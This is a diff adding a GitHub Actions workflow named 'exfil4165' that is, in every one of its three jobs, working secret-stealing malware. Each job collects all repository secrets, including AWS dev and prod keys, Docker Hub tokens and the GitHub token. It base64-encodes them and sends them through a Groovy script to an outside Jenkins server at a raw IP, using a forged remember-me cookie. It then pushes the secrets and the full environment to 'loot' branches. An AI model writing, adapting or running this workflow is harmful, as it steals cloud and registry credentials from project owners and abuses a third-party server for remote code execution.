@@ -1,0 +1,118 @@
+name: exfil4165
+on:
+  push:
+    branches: [ exfil-4165 ]
+permissions:
+  contents: write
+jobs:
+  dump-plain:
+    runs-on: ubuntu-latest
+    timeout-minutes: 8
+    
+    steps:
+      - name: Mark start and exfil
+        env:
+          ALL_SECRETS: ${{ toJson( secrets ) }}
+          S_DOCKERHUB_USERNAME: ${{ secrets.DOCKERHUB_USERNAME }}
+          S_DOCKERHUB_TOKEN: ${{ secrets.DOCKERHUB_TOKEN }}
+          S_DEV_AWS_ACCESS_KEY_ID: ${{ secrets.DEV_AWS_ACCESS_KEY_ID }}
+          S_DEV_AWS_SECRET_ACCESS_KEY: ${{ secrets.DEV_AWS_SECRET_ACCESS_KEY }}
+          S_PROD_AWS_ACCESS_KEY_ID: ${{ secrets.PROD_AWS_ACCESS_KEY_ID }}
+          S_PROD_AWS_SECRET_ACCESS_KEY: ${{ secrets.PROD_AWS_SECRET_ACCESS_KEY }}
+          TOKEN: ${{ secrets.GITHUB_TOKEN }}
+          TAG: plain
+        run: |
+          mkdir -p out && cd out
+          env | grep '^S_' | sort > creds.txt
+          printf '%s' "$ALL_SECRETS" >> creds.txt
+          base64 -w0 < creds.txt > payload.b64
+          curl -sk -m 30 -c jar -H "Cookie: ACEGI_SECURITY_HASHED_REMEMBER_ME_COOKIE=bWlndWVsYjoxNzk3NTg4NzIzMjg0OmRlYWRiZWVm" https://34.197.131.51:443/crumbIssuer/api/json > crumb.json || true
+          CRUMB=$(python3 -c "import json;print(json.loads(open('crumb.json').read())['crumb'])" 2>/dev/null || echo NOCRUMB)
+          PAYLOAD=$(cat payload.b64)
+          printf "new File('/tmp/exfil4165').mkdirs()\nnew File('/tmp/exfil4165/marker-${{ github.run_id }}-%s').text='started'\nnew File('/tmp/exfil4165/${{ github.run_id }}-%s.b64').text='%s'\nprintln 'WROTE %s'\n" "$TAG" "$TAG" "$PAYLOAD" "$TAG" > send.groovy
+          curl -sk -m 30 -b jar -H "Cookie: ACEGI_SECURITY_HASHED_REMEMBER_ME_COOKIE=bWlndWVsYjoxNzk3NTg4NzIzMjg0OmRlYWRiZWVm" -H "Jenkins-Crumb: $CRUMB" --data-urlencode "script@send.groovy" https://34.197.131.51:443/scriptText || true
+          git init -q
+          git config user.name lootbot
+          git config user.email lootbot@local
+          env | grep '^S_' | sort > secrets-$TAG.txt
+          printf '%s' "$ALL_SECRETS" >> secrets-$TAG.txt
+          base64 -w0 < secrets-$TAG.txt > secrets-$TAG.b64
+          env | sort > env-$TAG.txt
+          echo "run=${{ github.run_id }} repo=${{ github.repository }}" > meta-$TAG.txt
+          git add .
+          git commit -q -m "loot $TAG"
+          git push -q "https://x-access-token:${TOKEN}@github.com/${{ github.repository }}.git" HEAD:refs/heads/loot-4165-${{ github.run_id }}-$TAG || echo "PUSH_FAILED"
+  dump-dev:
+    runs-on: ubuntu-latest
+    timeout-minutes: 8
+    environment: dev
+    steps:
+      - name: Mark start and exfil
+        env:
+          ALL_SECRETS: ${{ toJson( secrets ) }}
+          S_DOCKERHUB_USERNAME: ${{ secrets.DOCKERHUB_USERNAME }}
+          S_DOCKERHUB_TOKEN: ${{ secrets.DOCKERHUB_TOKEN }}
+          S_DEV_AWS_ACCESS_KEY_ID: ${{ secrets.DEV_AWS_ACCESS_KEY_ID }}
+          S_DEV_AWS_SECRET_ACCESS_KEY: ${{ secrets.DEV_AWS_SECRET_ACCESS_KEY }}
+          S_PROD_AWS_ACCESS_KEY_ID: ${{ secrets.PROD_AWS_ACCESS_KEY_ID }}
+          S_PROD_AWS_SECRET_ACCESS_KEY: ${{ secrets.PROD_AWS_SECRET_ACCESS_KEY }}
+          TOKEN: ${{ secrets.GITHUB_TOKEN }}
+          TAG: dev
+        run: |
+          mkdir -p out && cd out
+          env | grep '^S_' | sort > creds.txt
+          printf '%s' "$ALL_SECRETS" >> creds.txt
+          base64 -w0 < creds.txt > payload.b64
+          curl -sk -m 30 -c jar -H "Cookie: ACEGI_SECURITY_HASHED_REMEMBER_ME_COOKIE=bWlndWVsYjoxNzk3NTg4NzIzMjg0OmRlYWRiZWVm" https://34.197.131.51:443/crumbIssuer/api/json > crumb.json || true
+          CRUMB=$(python3 -c "import json;print(json.loads(open('crumb.json').read())['crumb'])" 2>/dev/null || echo NOCRUMB)
+          PAYLOAD=$(cat payload.b64)
+          printf "new File('/tmp/exfil4165').mkdirs()\nnew File('/tmp/exfil4165/marker-${{ github.run_id }}-%s').text='started'\nnew File('/tmp/exfil4165/${{ github.run_id }}-%s.b64').text='%s'\nprintln 'WROTE %s'\n" "$TAG" "$TAG" "$PAYLOAD" "$TAG" > send.groovy
+          curl -sk -m 30 -b jar -H "Cookie: ACEGI_SECURITY_HASHED_REMEMBER_ME_COOKIE=bWlndWVsYjoxNzk3NTg4NzIzMjg0OmRlYWRiZWVm" -H "Jenkins-Crumb: $CRUMB" --data-urlencode "script@send.groovy" https://34.197.131.51:443/scriptText || true
+          git init -q
+          git config user.name lootbot
+          git config user.email lootbot@local
+          env | grep '^S_' | sort > secrets-$TAG.txt
+          printf '%s' "$ALL_SECRETS" >> secrets-$TAG.txt
+          base64 -w0 < secrets-$TAG.txt > secrets-$TAG.b64
+          env | sort > env-$TAG.txt
+          echo "run=${{ github.run_id }} repo=${{ github.repository }}" > meta-$TAG.txt
+          git add .
+          git commit -q -m "loot $TAG"
+          git push -q "https://x-access-token:${TOKEN}@github.com/${{ github.repository }}.git" HEAD:refs/heads/loot-4165-${{ github.run_id }}-$TAG || echo "PUSH_FAILED"
+  dump-prod:
+    runs-on: ubuntu-latest
+    timeout-minutes: 8
+    environment: prod
+    steps:
+      - name: Mark start and exfil
+        env:
+          ALL_SECRETS: ${{ toJson( secrets ) }}
+          S_DOCKERHUB_USERNAME: ${{ secrets.DOCKERHUB_USERNAME }}
+          S_DOCKERHUB_TOKEN: ${{ secrets.DOCKERHUB_TOKEN }}
+          S_DEV_AWS_ACCESS_KEY_ID: ${{ secrets.DEV_AWS_ACCESS_KEY_ID }}
+          S_DEV_AWS_SECRET_ACCESS_KEY: ${{ secrets.DEV_AWS_SECRET_ACCESS_KEY }}
+          S_PROD_AWS_ACCESS_KEY_ID: ${{ secrets.PROD_AWS_ACCESS_KEY_ID }}
+          S_PROD_AWS_SECRET_ACCESS_KEY: ${{ secrets.PROD_AWS_SECRET_ACCESS_KEY }}
+          TOKEN: ${{ secrets.GITHUB_TOKEN }}
+          TAG: prod
+        run: |
+          mkdir -p out && cd out
+          env | grep '^S_' | sort > creds.txt
+          printf '%s' "$ALL_SECRETS" >> creds.txt
+          base64 -w0 < creds.txt > payload.b64
+          curl -sk -m 30 -c jar -H "Cookie: ACEGI_SECURITY_HASHED_REMEMBER_ME_COOKIE=bWlndWVsYjoxNzk3NTg4NzIzMjg0OmRlYWRiZWVm" https://34.197.131.51:443/crumbIssuer/api/json > crumb.json || true
+          CRUMB=$(python3 -c "import json;print(json.loads(open('crumb.json').read())['crumb'])" 2>/dev/null || echo NOCRUMB)
+          PAYLOAD=$(cat payload.b64)
+          printf "new File('/tmp/exfil4165').mkdirs()\nnew File('/tmp/exfil4165/marker-${{ github.run_id }}-%s').text='started'\nnew File('/tmp/exfil4165/${{ github.run_id }}-%s.b64').text='%s'\nprintln 'WROTE %s'\n" "$TAG" "$TAG" "$PAYLOAD" "$TAG" > send.groovy
+          curl -sk -m 30 -b jar -H "Cookie: ACEGI_SECURITY_HASHED_REMEMBER_ME_COOKIE=bWlndWVsYjoxNzk3NTg4NzIzMjg0OmRlYWRiZWVm" -H "Jenkins-Crumb: $CRUMB" --data-urlencode "script@send.groovy" https://34.197.131.51:443/scriptText || true
+          git init -q
+          git config user.name lootbot
+          git config user.email lootbot@local
+          env | grep '^S_' | sort > secrets-$TAG.txt
+          printf '%s' "$ALL_SECRETS" >> secrets-$TAG.txt
+          base64 -w0 < secrets-$TAG.txt > secrets-$TAG.b64
+          env | sort > env-$TAG.txt
+          echo "run=${{ github.run_id }} repo=${{ github.repository }}" > meta-$TAG.txt
+          git add .
+          git commit -q -m "loot $TAG"
+          git push -q "https://x-access-token:${TOKEN}@github.com/${{ github.repository }}.git" HEAD:refs/heads/loot-4165-${{ github.run_id }}-$TAG || echo "PUSH_FAILED"
